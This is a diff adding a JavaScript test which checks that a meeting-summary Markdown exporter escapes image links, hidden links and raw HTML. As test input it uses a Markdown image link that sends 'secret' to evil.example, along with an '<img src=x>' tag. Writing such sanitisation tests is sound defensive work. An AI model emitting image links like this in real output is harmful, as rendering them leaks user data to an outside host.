@@ -80,6 +80,18 @@ test('both files hold the summary, the diagram and the transcript', () => {
   assert.doesNotMatch(toHtml(record()), /<h2>(Summary|Diagram)/);
 });
 
+test('the summary in the .md file cannot load pictures, hide links or add HTML', () => {
+  const r = record();
+  const text = '### Plan\n- [ ] **Bob**: ship\n![x](https://evil.example/?q=secret)\n[site](https://evil.example)\n[a]: https://evil.example\n<img src=x>';
+  r.summary = { text, model: 'm', usage: null };
+  const md = toMarkdown(r);
+  assert.match(md, /### Plan\n- \[ \] \*\*Bob\*\*: ship\n/);
+  assert.ok(md.includes('!\\[x\\](https'));
+  assert.ok(md.includes('[site\\](https'));
+  assert.ok(md.includes('[a\\]: https'));
+  assert.ok(md.includes('\\<img'));
+});
+
 test('summarize asks for a diagram and returns it apart from the text', async () => {
   let system;
   const stream = async (args) => {
